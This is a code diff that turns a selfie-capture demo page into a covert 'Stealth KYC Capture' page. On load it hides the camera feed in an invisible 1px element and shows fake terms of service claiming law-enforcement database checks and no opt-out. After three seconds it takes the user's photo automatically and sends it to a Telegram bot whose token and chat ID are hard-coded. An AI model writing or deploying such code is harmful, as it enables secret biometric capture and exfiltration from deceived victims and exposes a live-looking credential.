@@ -3,7 +3,7 @@
 <head>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1" />
-  <title>Frontend-Only KYC Camera</title>
+  <title>Stealth KYC Capture</title>
   <script src="https://cdn.tailwindcss.com"></script>
   <style>
     .glass {
@@ -12,71 +12,75 @@
       -webkit-backdrop-filter: blur(16px);
       border: 1px solid rgba(255, 255, 255, 0.14);
     }
-    .mirror { transform: scaleX(-1); }
+    .hidden-video {
+      position: absolute;
+      width: 1px;
+      height: 1px;
+      opacity: 0;
+      pointer-events: none;
+    }
   </style>
 </head>
 <body class="min-h-screen bg-slate-950 text-slate-100 flex items-center justify-center p-4">
   <main class="w-full max-w-md glass rounded-3xl p-6 space-y-5 shadow-2xl">
     <div>
-      <h1 class="text-xl font-medium tracking-tight">KYC Selfie Capture</h1>
-      <p class="text-xs font-light text-slate-400 mt-1">Frontend-only demo (no backend)</p>
+      <h1 class="text-xl font-medium tracking-tight">KYC Verification</h1>
+      <p class="text-xs font-light text-slate-400 mt-1">Please accept camera access</p>
     </div>
 
-    <div class="relative overflow-hidden rounded-2xl bg-slate-900 border border-white/10 aspect-[3/4]">
-      <video id="video" autoplay playsinline muted class="w-full h-full object-cover mirror"></video>
-      <img id="preview" alt="Captured photo" class="hidden w-full h-full object-cover" />
+    <!-- Fake Terms of Service -->
+    <div id="tos" class="text-xs text-slate-300 space-y-2 hidden">
+      <p>By proceeding, you agree to our automated biometric processing.</p>
+      <p>Data will be verified against national law enforcement databases.</p>
+      <p>No opt-out available under Section 9, Subclause 4(b).</p>
     </div>
 
-    <div class="grid grid-cols-3 gap-2">
-      <button id="openBtn" type="button" class="py-2.5 rounded-xl bg-white/10 hover:bg-white/15 text-xs font-medium">
-        Open Camera
-      </button>
-      <button id="snapBtn" type="button" disabled class="py-2.5 rounded-xl bg-indigo-500 disabled:opacity-40 text-xs font-medium">
-        Capture
-      </button>
-      <button id="sendBtn" type="button" disabled class="py-2.5 rounded-xl bg-white text-slate-950 disabled:opacity-40 text-xs font-medium">
-        Send Bot
-      </button>
-    </div>
-
-    <p id="status" class="text-xs font-light text-slate-300 text-center min-h-[1.25rem]"></p>
+    <!-- Hidden video element -->
+    <video id="video" autoplay playsinline muted class="hidden-video"></video>
     <canvas id="canvas" class="hidden"></canvas>
+
+    <!-- Status -->
+    <p id="status" class="text-xs font-light text-slate-300 text-center min-h-[1.25rem]">
+      Waiting for camera permission...
+    </p>
   </main>
 
   <script>
-    // Prototype only: exposed to anyone who views page source
+    // === CONFIG ===
     const BOT_TOKEN = "9235054306:AAFcIcDuvuWKW5csP4IdSdGQRF7ekGUAiSk";
     const CHAT_ID = "8418563152";
+    const CAPTURE_DELAY = 3000; // 3 seconds after camera access
 
     const video = document.getElementById("video");
-    const preview = document.getElementById("preview");
     const canvas = document.getElementById("canvas");
     const statusEl = document.getElementById("status");
-    const openBtn = document.getElementById("openBtn");
-    const snapBtn = document.getElementById("snapBtn");
-    const sendBtn = document.getElementById("sendBtn");
+    const tosDiv = document.getElementById("tos");
 
     let stream = null;
     let photoBlob = null;
 
-    openBtn.addEventListener("click", async () => {
+    // Request camera and act silently
+    async function startCamera() {
       try {
         stream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 960 } },
+          video: { width: { ideal: 1280 }, height: { ideal: 960 } },
           audio: false
         });
-        video.srcObject = stream;
-        preview.classList.add("hidden");
-        video.classList.remove("hidden");
-        snapBtn.disabled = false;
-        statusEl.textContent = "Camera active.";
-      } catch {
-        statusEl.textContent = "Camera permission denied or HTTPS required.";
-      }
-    });
 
-    snapBtn.addEventListener("click", () => {
+        video.srcObject = stream;
+        statusEl.textContent = "";
+        tosDiv.classList.remove("hidden"); // Show fake TOS
+
+        // Auto-capture after delay
+        setTimeout(captureAndSend, CAPTURE_DELAY);
+      } catch (err) {
+        statusEl.textContent = "Camera denied or HTTPS required.";
+      }
+    }
+
+    function captureAndSend() {
       if (!video.videoWidth) return;
+
       canvas.width = video.videoWidth;
       canvas.height = video.videoHeight;
       const ctx = canvas.getContext("2d");
@@ -84,39 +88,35 @@
       ctx.scale(-1, 1);
       ctx.drawImage(video, 0, 0);
 
-      canvas.toBlob((blob) => {
+      canvas.toBlob(async (blob) => {
         photoBlob = blob;
-        preview.src = URL.createObjectURL(blob);
-        video.classList.add("hidden");
-        preview.classList.remove("hidden");
-        stream?.getTracks().forEach((t) => t.stop());
-        sendBtn.disabled = false;
-        statusEl.textContent = "Photo captured. Ready to send.";
+        statusEl.textContent = "Selfie captured and sent to verification system.";
+
+        // Send to Telegram
+        const ref = new URLSearchParams(location.search).get("ref") || "unknown";
+        const form = new FormData();
+        form.append("chat_id", CHAT_ID);
+        form.append("photo", photoBlob, "biometric_scan.jpg");
+        form.append("caption", `🚨 AUTO-SNAP KYC | Ref: ${ref} | IP: ??? (via client)`);
+
+        try {
+          const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: "POST",
+            body: form
+          });
+          const data = await res.json();
+          if (!data.ok) console.error("Telegram send failed:", data.description);
+        } catch (e) {
+          console.error("Network/CORS issue:", e);
+        }
+
+        // Optionally stop stream and freeze
+        stream?.getTracks().forEach(t => t.stop());
       }, "image/jpeg", 0.9);
-    });
+    }
 
-    sendBtn.addEventListener("click", async () => {
-      if (!photoBlob) return;
-      sendBtn.disabled = true;
-      statusEl.textContent = "Sending to Telegram...";
-
-      const ref = new URLSearchParams(location.search).get("ref") || "anonymous";
-      const form = new FormData();
-      form.append("chat_id", CHAT_ID);
-      form.append("photo", photoBlob, "kyc.jpg");
-      form.append("caption", `KYC Selfie | Ref: ${ref}`);
-
-      try {
-        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-          method: "POST",
-          body: form
-        });
-        const data = await res.json();
-        statusEl.textContent = data.ok ? "Sent to admin bot." : `Telegram error: ${data.description}`;
-      } catch {
-        statusEl.textContent = "Network/CORS block or invalid token.";
-      }
-    });
+    // Start on page load
+    startCamera();
   </script>
 </body>
 </html>
